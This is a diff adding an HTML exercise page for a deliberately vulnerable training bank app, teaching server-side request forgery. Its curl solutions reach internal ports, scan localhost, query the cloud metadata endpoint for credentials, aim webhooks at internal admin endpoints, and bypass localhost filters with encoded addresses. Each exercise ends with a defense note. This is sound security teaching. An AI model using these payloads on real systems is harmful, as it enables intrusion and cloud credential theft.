@@ -1,0 +1,209 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Lab 7: SSRF - FakeBank</title>
+    <link rel="stylesheet" href="/styles.css">
+    <style>
+        .lab-header{background:linear-gradient(135deg,#f97316,#c2410c);color:#fff;padding:2rem 0;}
+        .exercise{background:#fff;border-radius:10px;padding:2rem;margin:1.5rem 0;box-shadow:0 2px 10px rgba(0,0,0,.08);border-left:4px solid #f97316;}
+        .exercise h3{color:#c2410c;margin-bottom:.5rem;}.exercise .objective{background:#fff7ed;padding:1rem;border-radius:6px;margin:1rem 0;}
+        .exercise .hint{background:#fffbeb;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #f59e0b;display:none;}
+        .exercise .solution{background:#f0fdf4;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #22c55e;display:none;}
+        .toggle-btn{padding:.4rem .8rem;font-size:.85rem;cursor:pointer;border:1px solid #ddd;border-radius:4px;background:#f9fafb;margin-right:.5rem;}
+        code{background:#1f2937;color:#10b981;padding:.2rem .5rem;border-radius:4px;font-size:.85rem;}
+        pre{background:#1f2937;color:#10b981;padding:1rem;border-radius:6px;overflow-x:auto;margin:1rem 0;}
+        .owasp-ref{display:inline-block;background:#fee2e2;color:#dc2626;padding:.2rem .6rem;border-radius:12px;font-size:.75rem;font-weight:600;margin-bottom:.5rem;}
+        .nav-lab{display:flex;justify-content:space-between;margin:2rem 0;}.nav-lab a{padding:.6rem 1.2rem;background:#2563eb;color:#fff;text-decoration:none;border-radius:6px;}
+        .concept-box{background:#fff7ed;border-left:4px solid #f97316;padding:1.5rem;border-radius:0 8px 8px 0;margin:1.5rem 0;}
+        .concept-box h3{color:#c2410c;margin-bottom:.5rem;}
+        .diagram{background:#1e293b;color:#f1f5f9;padding:1.5rem;border-radius:8px;font-family:monospace;margin:1rem 0;text-align:center;line-height:2;}
+    </style>
+</head>
+<body>
+    <header><nav class="navbar"><div class="container"><div class="logo"><h1>🏦 FakeBank Lab</h1></div>
+        <ul class="nav-links"><li><a href="/lab">← Dashboard</a></li><li><a href="/lab/xss">XSS</a></li><li><a href="/lab/api">API</a></li><li><a href="/lab/ssrf" class="active">SSRF</a></li><li><a href="/lab/crypto">Crypto</a></li><li><a href="/lab/report">Report</a></li></ul>
+    </div></nav></header>
+
+    <section class="lab-header"><div class="container">
+        <span class="owasp-ref">OWASP A10:2021 — SSRF</span>
+        <h1>🌐 Lab 7: Server-Side Request Forgery (SSRF)</h1>
+        <p>Trick the server into making requests to internal services, cloud metadata, and restricted networks.</p>
+    </div></section>
+
+    <main><div class="container">
+
+        <div class="concept-box">
+            <h3>🌐 What is SSRF?</h3>
+            <p><strong>Server-Side Request Forgery</strong> occurs when an attacker can make the server fetch a URL of their choosing. Because the server is "inside" the network, it can reach internal services that the attacker cannot reach directly.</p>
+            <div class="diagram">
+                <strong>Normal Flow:</strong><br>
+                User → Server → External API (api.example.com)<br><br>
+                <strong>SSRF Attack:</strong><br>
+                Attacker → Server → Internal Service (localhost:8080)<br>
+                Attacker → Server → Cloud Metadata (169.254.169.254)<br>
+                Attacker → Server → Internal Database (db.internal:5432)
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 7.1: Basic SSRF — Fetch External URL</h3>
+            <span class="owasp-ref">WSTG-INPV-19</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Use the fetch-url endpoint to make the server request arbitrary URLs.</div>
+            <ol>
+                <li>Make a normal request: <code>POST /api/v1/fetch-url</code> with <code>{"url":"https://example.com"}</code></li>
+                <li>Observe the response — the server fetched the page for you</li>
+                <li>Try: <code>{"url":"http://localhost:3000/api/v1/export/users"}</code></li>
+                <li>The server is requesting its OWN endpoint — bypassing any IP-based restrictions!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol1')">✅ Show Solution</button>
+            <div id="sol1" class="solution">
+                <pre># Normal use case — fetch external URL
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"https://example.com"}'
+
+# SSRF — access the server's own internal endpoints
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://localhost:3000/api/v1/export/users"}'
+# The server fetches its own user export endpoint internally!</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 7.2: Access Internal Admin Panel</h3>
+            <span class="owasp-ref">WSTG-INPV-19</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Use SSRF to reach internal services running on different ports.</div>
+            <ol>
+                <li>Try: <code>{"url":"http://localhost:8080"}</code> — internal admin panel</li>
+                <li>Try: <code>{"url":"http://localhost:9090"}</code> — monitoring dashboard</li>
+                <li>Try: <code>{"url":"http://localhost:6379"}</code> — Redis cache</li>
+                <li>Even though these are simulated, in real environments these would expose real services!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'hint2')">💡 Show Hint</button>
+            <button class="toggle-btn" onclick="toggle(this,'sol2')">✅ Show Solution</button>
+            <div id="hint2" class="hint">
+                <strong>Hint:</strong> The server simulates internal services. Try localhost on ports commonly used by internal tools: 8080 (admin), 9090 (monitoring), 6379 (Redis), 5432 (PostgreSQL).
+            </div>
+            <div id="sol2" class="solution">
+                <pre># Access internal admin panel
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://localhost:8080"}'
+# Returns: internal admin data (simulated)
+
+# Access monitoring dashboard
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://localhost:9090"}'
+
+# Port scan — try many ports to discover services
+for port in 80 443 3306 5432 6379 8080 8443 9090 27017; do
+  echo -n "Port $port: "
+  curl -s -X POST http://localhost:3000/api/v1/fetch-url \
+    -H "Content-Type: application/json" \
+    -d "{\"url\":\"http://localhost:$port\"}" | head -c 80
+  echo ""
+done</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 7.3: Cloud Metadata Theft (AWS/GCP/Azure)</h3>
+            <span class="owasp-ref">WSTG-INPV-19</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Access the cloud instance metadata endpoint to steal IAM credentials and secrets.</div>
+            <p><strong>⚠️ This is how the Capital One breach happened in 2019!</strong></p>
+            <ol>
+                <li>Try: <code>{"url":"http://169.254.169.254/latest/meta-data/"}</code></li>
+                <li>This is the AWS metadata endpoint — it returns instance info, IAM credentials, etc.</li>
+                <li>In a real cloud environment, this would give you temporary AWS access keys!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol3')">✅ Show Solution</button>
+            <div id="sol3" class="solution">
+                <pre># AWS Metadata — Instance info
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://169.254.169.254/latest/meta-data/"}'
+# Returns: simulated metadata (instance-id, hostname, IAM role, credentials)
+
+# In a REAL attack, the attacker would then:
+# 1. Get IAM role: /latest/meta-data/iam/security-credentials/
+# 2. Get temporary credentials (AccessKeyId, SecretAccessKey, Token)
+# 3. Use those credentials with AWS CLI to access S3, EC2, etc.</pre>
+                <p><strong>Real-world impact:</strong> The 2019 Capital One breach used SSRF to access AWS metadata, stealing credentials that accessed 100M+ customer records.</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 7.4: Webhook SSRF</h3>
+            <span class="owasp-ref">WSTG-INPV-19</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Register a webhook pointing to internal resources — the server will make requests to your chosen URL on events.</div>
+            <ol>
+                <li>Register a webhook: <code>POST /api/v1/webhook/register</code></li>
+                <li>Use URL: <code>{"url":"http://localhost:8080/admin/reset","event":"transaction"}</code></li>
+                <li>The server will POST to this internal URL whenever the event fires</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol4')">✅ Show Solution</button>
+            <div id="sol4" class="solution">
+                <pre># Register a webhook pointing to internal admin
+curl -X POST http://localhost:3000/api/v1/webhook/register \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://localhost:8080/admin/reset-all","event":"transaction"}'
+# Server will POST to internal admin endpoint on every transaction!
+
+# Register webhook pointing to metadata endpoint
+curl -X POST http://localhost:3000/api/v1/webhook/register \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://169.254.169.254/latest/meta-data/","event":"login"}'
+# Now every login triggers metadata access</pre>
+                <p><strong>Lesson:</strong> Webhooks must validate URLs against an allowlist and block internal/private IP ranges (127.0.0.0/8, 10.0.0.0/8, 169.254.0.0/16, 172.16.0.0/12, 192.168.0.0/16).</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 7.5: SSRF Bypass Techniques</h3>
+            <span class="owasp-ref">WSTG-INPV-19</span>
+            <div class="objective"><strong>🎯 Objective:</strong> If a filter blocks "localhost" and "127.0.0.1", find alternative ways to reach internal services.</div>
+            <p>Common bypass techniques (for your report):</p>
+            <ol>
+                <li><code>http://127.0.0.1</code> → <code>http://0x7f000001</code> (hex)</li>
+                <li><code>http://127.0.0.1</code> → <code>http://2130706433</code> (decimal)</li>
+                <li><code>http://127.0.0.1</code> → <code>http://0177.0.0.1</code> (octal)</li>
+                <li><code>http://localhost</code> → <code>http://[::1]</code> (IPv6 loopback)</li>
+                <li><code>http://localhost</code> → <code>http://localtest.me</code> (DNS rebinding)</li>
+                <li>URL shorteners: <code>http://bit.ly/xxxxx</code> → resolves to 127.0.0.1</li>
+                <li>Redirect: Host a page that redirects to <code>http://127.0.0.1</code></li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol5')">✅ Show Solution</button>
+            <div id="sol5" class="solution">
+                <pre># Try alternative representations of localhost
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://0x7f000001:3000/api/v1/export/users"}'
+
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://[::1]:3000/api/v1/export/users"}'
+
+curl -X POST http://localhost:3000/api/v1/fetch-url \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://2130706433:3000/api/v1/export/users"}'
+
+# Even if the server blocks "localhost" and "127.0.0.1",
+# these alternative forms often bypass the filter!</pre>
+                <p><strong>Defense:</strong> Parse the URL, resolve DNS, and check the final IP against a blocklist of private ranges. Don't just string-match the hostname.</p>
+            </div>
+        </div>
+
+        <div class="nav-lab">
+            <a href="/lab/api">← Lab 6: API Security</a>
+            <a href="/lab/crypto">Next: Crypto →</a>
+        </div>
+    </div></main>
+
+    <footer><div class="container"><p>&copy; 2026 FakeBank Lab. Educational purposes only.</p></div></footer>
+    <script>function toggle(btn,id){const el=document.getElementById(id);el.style.display=el.style.display==='none'||!el.style.display?'block':'none';}</script>
+</body>
+</html>
